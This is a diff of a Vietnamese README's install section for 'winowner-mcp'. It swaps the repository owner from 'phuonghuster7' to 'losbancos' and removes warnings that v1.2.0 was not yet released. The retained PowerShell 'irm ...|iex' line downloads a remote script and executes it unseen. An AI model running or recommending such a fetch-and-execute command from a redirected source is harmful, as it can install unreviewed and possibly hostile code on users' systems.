@@ -4,15 +4,15 @@
 
 ## 1. Cài đặt
 
-v1.2.0 chưa được phát hành. Chỉ chạy lệnh dưới đây sau khi xác nhận bản phát hành v1.2.0 đã có trên [GitHub Releases](https://github.com/phuonghuster7/winowner-mcp/releases). Khi đó, mở CMD:
+Mở CMD trên Windows (hoặc tải gói ZIP `v1.2.0` đã kiểm chứng tại [GitHub Releases](https://github.com/losbancos/winowner-mcp/releases)):
 
 ```cmd
-powershell -NoP -C "irm https://github.com/phuonghuster7/winowner-mcp/raw/v1.2.0/go.ps1|iex"
+powershell -NoP -C "irm https://github.com/losbancos/winowner-mcp/raw/v1.2.0/go.ps1|iex"
 ```
 
 **THÀNH CÔNG**: bộ cài đã tự kiểm tra dịch vụ và xác thực trên máy. **THẤT BẠI**: xem thông báo lỗi. Không tắt phần mềm bảo mật.
 
-Ghi chú: lệnh chỉ hoạt động sau khi tag v1.2.0 được phát hành.
+Ghi chú: đối chiếu SHA-256 trên GitHub Releases trước khi chạy nếu cài thủ công từ ZIP.
 
 ## 2. Kết nối riêng
 
